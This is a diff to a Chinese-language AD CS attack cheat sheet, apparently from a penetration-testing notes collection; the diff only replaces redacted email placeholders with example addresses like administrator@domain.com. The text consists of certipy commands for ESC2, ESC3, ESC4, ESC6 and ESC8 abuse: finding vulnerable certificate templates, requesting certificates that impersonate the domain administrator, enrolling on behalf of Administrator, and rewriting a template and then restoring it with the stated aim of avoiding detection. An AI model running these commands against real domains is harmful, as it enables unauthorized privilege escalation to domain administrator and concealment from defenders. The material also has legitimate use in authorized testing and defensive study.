@@ -16,14 +16,14 @@
 **1. 探测ESC2模板**  _[linux]_
 _探测ESC2模板_
 ```
-certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP
+certipy find -u user@domain.com -p password -dc-ip DC_IP
 查找Any Purpose或CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT模板
 ```
 
 **2. 请求证书**  _[linux]_
 _请求管理员证书_
 ```
-certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -target DC_IP -template VULNERABLE_TEMPLATE -upn <EMAIL-REDACTED>
+certipy req -u user@domain.com -p password -ca CA_NAME -target DC_IP -template VULNERABLE_TEMPLATE -upn administrator@domain.com
 ```
 
 **3. 使用证书认证**  _[linux]_
@@ -46,21 +46,21 @@ certipy auth -pfx administrator.pfx -dc-ip DC_IP
 **1. 探测ESC3**  _[linux]_
 _探测ESC3配置_
 ```
-certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP
+certipy find -u user@domain.com -p password -dc-ip DC_IP
 查找具有Enrollment Agent权限的模板
 ```
 
 **2. 获取注册代理证书**  _[linux]_
 _获取注册代理证书_
 ```
-certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template EnrollmentAgent
+certipy req -u user@domain.com -p password -ca CA_NAME -template EnrollmentAgent
 获取注册代理证书
 ```
 
 **3. 代表其他用户请求证书**  _[linux]_
 _代表管理员请求证书_
 ```
-certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template User -on-behalf-of DOMAIN\\Administrator -pfx agent.pfx
+certipy req -u user@domain.com -p password -ca CA_NAME -template User -on-behalf-of DOMAIN\\Administrator -pfx agent.pfx
 ```
 
 ---
@@ -76,27 +76,27 @@ certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template User -on-behal
 **1. 探测ESC4**  _[linux]_
 _探测模板权限_
 ```
-certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP
+certipy find -u user@domain.com -p password -dc-ip DC_IP
 查找用户有写权限的模板
 ```
 
 **2. 修改模板配置**  _[linux]_
 _修改模板配置_
 ```
-certipy template -u <EMAIL-REDACTED> -p password -template VULNERABLE_TEMPLATE -save-old
+certipy template -u user@domain.com -p password -template VULNERABLE_TEMPLATE -save-old
 修改模板为ESC1配置
 ```
 
 **3. 请求证书**  _[linux]_
 _请求管理员证书_
 ```
-certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template VULNERABLE_TEMPLATE -upn <EMAIL-REDACTED>
+certipy req -u user@domain.com -p password -ca CA_NAME -template VULNERABLE_TEMPLATE -upn administrator@domain.com
 ```
 
 **4. 恢复模板配置**  _[linux]_
 _恢复模板配置_
 ```
-certipy template -u <EMAIL-REDACTED> -p password -template VULNERABLE_TEMPLATE -configuration old_config.json
+certipy template -u user@domain.com -p password -template VULNERABLE_TEMPLATE -configuration old_config.json
 恢复原配置避免检测
 ```
 
@@ -113,14 +113,14 @@ certipy template -u <EMAIL-REDACTED> -p password -template VULNERABLE_TEMPLATE -
 **1. 探测ESC6**  _[linux]_
 _探测CA配置_
 ```
-certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP
+certipy find -u user@domain.com -p password -dc-ip DC_IP
 查找EDITF_ATTRIBUTESUBJECTALTNAME2标志
 ```
 
 **2. 请求证书**  _[linux]_
 _请求管理员证书_
 ```
-certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template User -alt <EMAIL-REDACTED>
+certipy req -u user@domain.com -p password -ca CA_NAME -template User -alt administrator@domain.com
 使用-alt参数指定SAN
 ```
 
@@ -143,7 +143,7 @@ certipy auth -pfx administrator.pfx -dc-ip DC_IP
 **1. 探测ESC8**  _[linux]_
 _探测HTTP端点_
 ```
-certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP
+certipy find -u user@domain.com -p password -dc-ip DC_IP
 查找HTTP证书端点
 ```
 
